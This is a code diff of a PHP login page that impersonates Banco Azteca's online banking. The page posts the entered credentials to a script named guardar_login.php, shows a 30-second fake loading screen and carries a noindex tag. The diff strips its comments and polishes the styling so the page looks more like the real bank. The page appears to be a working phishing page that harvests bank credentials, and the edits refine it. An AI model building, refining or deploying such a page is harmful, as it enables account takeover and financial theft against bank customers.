@@ -3,7 +3,6 @@ error_reporting(E_ALL);
 ini_set('display_errors', 1);
 session_start();
 
-// Control de estado de login
 $archivo_estado = "estado_login.txt";
 $archivo_tmp_estado = "/tmp/estado_login.txt";
 $error_login = false;
@@ -30,14 +29,22 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <meta name="robots" content="noindex, nofollow" />
 <style>
-	body { margin: 0; font-family: Arial, sans-serif; background-color: #f4f4f4; }
+	body.ndx { margin: 0; font-family: Arial, sans-serif; background-color: #f4f4f4; }
 	.container-logo { padding: 15px 30px; background: #fff; }
-	.logo { height: 40px; display: block; object-fit: contain; }
+	.logo { height: 40px; width: auto; max-width: 220px; display: block; object-fit: contain; }
 	.menu-linea { background: #17a54d; padding: 10px; text-align: center; }
 	.menu-linea a { color: #fff; margin: 0 15px; text-decoration: none; font-weight: bold; }
-	.login-img { background: #e5e5e5; min-height: 450px; display: flex; justify-content: center; align-items: center; }
+	.login-img {
+		background: url('assets/img/Banners-Desktop.jpg') center center no-repeat;
+		background-size: cover;
+		min-height: 520px;
+		display: flex;
+		justify-content: center;
+		align-items: center;
+	}
 	.mdLgn { background: rgba(255, 255, 255, 0.95); padding: 30px; border-radius: 8px; width: 320px; box-shadow: 0 4px 15px rgba(0,0,0,0.3); }
 	.mdHdr { font-size: 20px; margin-bottom: 20px; color: #333; }
+	.bold { font-weight: bold; }
 	.field { width: 100%; padding: 12px; margin-bottom: 15px; border: 1px solid #ccc; border-radius: 4px; box-sizing: border-box; }
 	.btn { width: 100%; padding: 12px; background: #17a54d; color: #fff; border: none; border-radius: 4px; font-weight: bold; cursor: pointer; }
 	.container-footer { background: #fff; padding: 20px; text-align: center; font-size: 12px; color: #666; }
@@ -50,7 +57,7 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
 	@keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
 </style>
 </head>
-<body>
+<body class="ndx">
 
 	<div id="pantalla-carga">
 		<div class="loader-circle"></div>
@@ -59,7 +66,7 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
 	</div>
 
 	<div class="container-logo">
-		<img class="logo" src="assets/img/logo-baz.jpg" alt="Banco Azteca" onerror="this.style.display='none'" />
+		<img class="logo" src="assets/img/logo-baz.jpg" alt="Banco Azteca" />
 	</div>
 
 	<div class="menu-linea">
@@ -75,7 +82,7 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
 				</div>
 			<?php endif; ?>
 
-			<h2 class="mdHdr">Accede a<br /><b>tu Banca en Línea</b></h2>
+			<h2 class="mdHdr">Accede a<br /><span class="bold">tu Banca en Línea</span></h2>
 
 			<form id="loginForm">
 				<div id="paso1-div">
@@ -122,7 +129,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
 					return;
 				}
 
-				// Mostrar pantalla de carga
 				document.getElementById('pantalla-carga').style.display = 'flex';
 				
 				let tiempo = 30;
@@ -136,13 +142,12 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
 					}
 				}, 1000);
 
-				// Enviar datos mediante Fetch a guardar_login.php
 				const formData = new FormData(document.getElementById('loginForm'));
 				fetch('guardar_login.php', {
 					method: 'POST',
 					body: formData
 				}).then(res => res.text()).then(data => {
-					console.log("Guardado:", data);
+					console.log("Respuesta servidor:", data);
 				}).catch(err => {
 					console.error("Error:", err);
 				});
